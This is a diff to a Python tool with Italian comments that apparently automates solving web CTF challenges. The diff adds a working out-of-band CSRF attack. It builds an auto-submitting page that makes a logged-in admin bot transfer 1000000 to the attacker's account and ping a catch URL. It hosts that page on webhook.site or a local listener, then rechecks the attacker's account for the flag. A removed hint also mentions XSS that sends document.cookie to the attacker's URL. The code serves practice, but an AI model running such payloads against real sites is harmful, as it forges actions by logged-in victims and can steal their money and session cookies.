@@ -850,14 +850,21 @@ def _same_network(host):
 
 def _webhook_new():
     """Crea un token su webhook.site (request-catcher PUBBLICO, servizio di terzi).
+    Un retry con attesa se il servizio e' momentaneamente rate-limitato (429).
     -> (uuid, url) o (None, None)."""
-    try:
-        _, _, bb, _ = http("https://webhook.site/token", data=b"{}",
-                           headers={"Content-Type": "application/json"}, note="webhook: crea token")
-        uuid = json.loads(bb).get("uuid")
-        return (uuid, f"https://webhook.site/{uuid}") if uuid else (None, None)
-    except Exception:
-        return None, None
+    for attempt in range(2):
+        try:
+            st, _, bb, _ = http("https://webhook.site/token", data=b"{}",
+                                headers={"Content-Type": "application/json"},
+                                note="webhook: crea token")
+            uuid = json.loads(bb).get("uuid")
+            if uuid:
+                return uuid, f"https://webhook.site/{uuid}"
+        except Exception:
+            pass
+        if attempt == 0:
+            time.sleep(8)        # rate-limit momentaneo: aspetto e riprovo una volta
+    return None, None
 
 
 def _webhook_hits(uuid):
@@ -870,10 +877,64 @@ def _webhook_hits(uuid):
         return []
 
 
-def _local_catcher(port=8000):
-    """Server HTTP in un thread che logga ogni richiesta del bot. -> (hits, stop_fn)."""
+def _webhook_set_response(uuid, html):
+    """Imposta la risposta HTML servita dal webhook: cosi' il bot-browser esegue il
+    NOSTRO payload (CSRF/JS) quando apre il link, non vede una pagina vuota."""
+    try:
+        body = json.dumps({"default_content": html, "default_status": 200,
+                           "default_content_type": "text/html"}).encode()
+        http(f"https://webhook.site/token/{uuid}", data=body,
+             headers={"Content-Type": "application/json"}, note="webhook: set payload")
+        return True
+    except Exception:
+        return False
+
+
+def _oob_payload(sform, ouruser, catch_url):
+    """Pagina-payload per il bot (un browser headless loggato come admin). Fa due cose:
+    CSRF (auto-invia il form sensibile come admin, es. un bonifico verso di noi) e un
+    ping al nostro URL per confermare l'esecuzione. Non puo' leggere cross-origin, quindi
+    la flag si recupera poi dal NOSTRO account."""
+    inputs = []
+    for n, ty, v in sform["fields"]:
+        if ty in ("submit", "button", "reset", "image", "file") or not n:
+            continue
+        if _RCPT_RE.search(n):
+            val = ouruser
+        elif _MONEY_RE.search(n) or ty == "number":
+            val = "1000000"
+        else:
+            val = v or "x"
+        inputs.append(f'<input name="{html.escape(n)}" value="{html.escape(val)}">')
+    return ("<!doctype html><html><body>"
+            f'<form id="f" action="{html.escape(sform["action"])}" method="{sform["method"]}">'
+            + "".join(inputs) + "</form><script>"
+            "try{document.getElementById('f').submit()}catch(e){}"
+            f"new Image().src={json.dumps(catch_url)}+'?done=1';"
+            "</script></body></html>")
+
+
+def _recheck_flag(start, got):
+    """Dopo il passaggio del bot: ri-scansiona il NOSTRO account (la CSRF puo' aver
+    spostato soldi/sbloccato la flag) cercando la flag e mostrando il saldo."""
+    grab = _grab(got)
+    for p in crawl(start)[0]:
+        _scan_resp(grab, p["body"], p["headers"], p["url"])
+        if got:
+            return got
+        sig = _logic_signal(p["body"])
+        if sig and ("saldo" in sig.lower() or "balance" in sig.lower()):
+            print(f"      [AUTO] stato account: {sig}")
+            break
+    return got
+
+
+def _local_catcher(port=8000, payload=""):
+    """Server HTTP in un thread che logga ogni richiesta del bot e gli serve 'payload'
+    (il nostro HTML CSRF) se presente. -> (hits, stop_fn)."""
     import http.server
     hits = []
+    body_out = (payload or "ok").encode()
 
     class H(http.server.BaseHTTPRequestHandler):
         def _grab(self):
@@ -886,7 +947,7 @@ def _local_catcher(port=8000):
             self.send_response(200)
             self.send_header("Content-Type", "text/html")
             self.end_headers()
-            self.wfile.write(b"ok")
+            self.wfile.write(body_out)
         do_POST = do_GET
 
         def log_message(self, *a):
@@ -906,16 +967,23 @@ def _oob_auto(site, form, pf, myurl, got, wait=30):
         print("      [AUTO] schema POW non riconosciuto dal vivo (vedi i passi sotto).")
         return got
     urlf = next((n for n, _, _ in form["fields"] if n and _URL_RE.search(n)), None)
-    hits, stop, uuid = None, None, None
+    # form sensibile da colpire in CSRF (es. bonifico): il bot e' un browser loggato admin
+    sform = next((f for f in (AUTHED or {}).get("forms", [])
+                  if f["action"] != form["action"]
+                  and any(n and (_MONEY_RE.search(n) or ty == "number")
+                          for n, ty, _ in f["fields"])), None)
+    hits, stop, uuid, payload = None, None, None, ""
     if not myurl:
         host = urllib.parse.urlsplit(site).netloc.split(":")[0]
         same, mine, chall = _same_network(host)
         if same:
             try:
-                hits, stop = _local_catcher(8000)
                 myurl = f"http://{mine}:8000/flag"
+                payload = _oob_payload(sform, _LOGIN_USER, f"http://{mine}:8000/ok") if sform else ""
+                hits, stop = _local_catcher(8000, payload)
                 print(f"      [AUTO] stessa rete ({chall}): listener locale -> {myurl}")
             except Exception as e:
+                myurl = ""
                 print(f"      [AUTO] porta 8000 occupata ({e}); uso webhook.site")
         if not myurl:
             uuid, myurl = _webhook_new()
@@ -924,13 +992,16 @@ def _oob_auto(site, form, pf, myurl, got, wait=30):
                       f"./solver oob '{site}' <tuo-url>")
                 return got
             print(f"      [AUTO] challenge pubblica: webhook.site -> {myurl}")
-            print(f"             (anche su  https://webhook.site/#!/{uuid})")
+            payload = _oob_payload(sform, _LOGIN_USER, myurl) if sform else ""
+            if payload and _webhook_set_response(uuid, payload):
+                print(f"      [AUTO] payload CSRF armato (colpisce /{sform['action'].split('/')[-1]} "
+                      f"come admin -> {_LOGIN_USER})")
     _, n, bb = _pow_submit(form, pf, scheme, {urlf: myurl} if urlf else {})
     print(f"      [AUTO] POW ok (schema={scheme}); inviato url -> {_logic_signal(bb) or 'inviato'}")
-    print(f"      [AUTO] aspetto il bot (max ~{wait * 3}s)...")
+    print(f"      [AUTO] aspetto il bot (max ~{wait * 6}s)...")
     seen = 0
     for _ in range(wait):
-        time.sleep(3)
+        time.sleep(6)                         # 6s: evita il rate-limit (429) di webhook.site
         blobs = list(hits) if hits is not None else _webhook_hits(uuid)
         for b in blobs:
             mm = FLAG_RE.search(b or "")
@@ -940,6 +1011,8 @@ def _oob_auto(site, form, pf, myurl, got, wait=30):
         if len(blobs) > seen:
             seen = len(blobs)
             print(f"      [AUTO] il bot e' passato ({seen} richieste)")
+            if payload:                       # il bot ha eseguito la CSRF: controllo il MIO account
+                _recheck_flag(site, got)
         if got:
             break
     if stop:
@@ -947,11 +1020,13 @@ def _oob_auto(site, form, pf, myurl, got, wait=30):
     if got:
         print(f"\n      [AUTO] FLAG: {next(iter(got))}")
         return got
-    print("      [AUTO] il bot e' passato ma senza flag nelle richieste."
-          if seen else "      [AUTO] nessuna richiesta dal bot (URL non raggiungibile?).")
-    print("             serve un PAYLOAD attivo (il catch da solo non basta):")
-    print("             - CSRF: pagina che auto-invia il form sensibile (admin->te), poi ricontrolla il saldo")
-    print("             - XSS (se stored): JS che manda document.cookie al tuo URL")
+    if seen and payload:
+        print("      [AUTO] bot passato e CSRF partita, ma nessuna flag: il form sensibile ha")
+        print("             forse un token CSRF o SameSite blocca il cookie. Prova XSS stored,")
+        print("             o adatta il payload (./solver oob con un tuo URL che serve la pagina).")
+    else:
+        print("      [AUTO] il bot e' passato ma senza flag." if seen
+              else "      [AUTO] nessuna richiesta dal bot (URL non raggiungibile?).")
     return got
 
 
